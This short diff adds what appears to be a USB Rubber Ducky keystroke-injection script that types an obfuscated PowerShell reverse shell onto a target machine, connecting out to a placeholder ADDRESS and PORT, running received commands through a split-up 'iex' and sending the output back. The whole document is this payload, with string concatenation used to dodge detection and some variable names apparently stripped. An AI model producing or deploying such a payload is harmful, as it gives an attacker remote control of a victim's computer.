@@ -1,0 +1,14 @@
+STRING $
+STRING =[TyPE]('tExT'+'.enCOD'+'InG');$
+STRING =.('New'+'-Obj'+'ect') System.Net.Sockets.TCPClient( ADDRESS , PORT );$
+STRING =$
+STRING .GetStream();[byte[]]$b=0..65535|&('%'){0};while(($
+STRING .Read($b,0,$b.Length))-ne 0){;$d=(&('New'+'-Ob'+'ject') -TypeName System.Text.ASCIIEncoding).GetString($b,0,$
+STRING );$X=(&('ie'+'x') $d 2>&1 | .('Out'+'-St'+'ring'));$Z=$X+'Ducky_
+STRING @PS '+(&('g'+'l'))+'> ';$
+STRING =($
+STRING ::ASCII).GetBytes($Z);$
+STRING .Write($
+STRING ,0,$
+STRING .Length);$
+STRING .Flush()};$
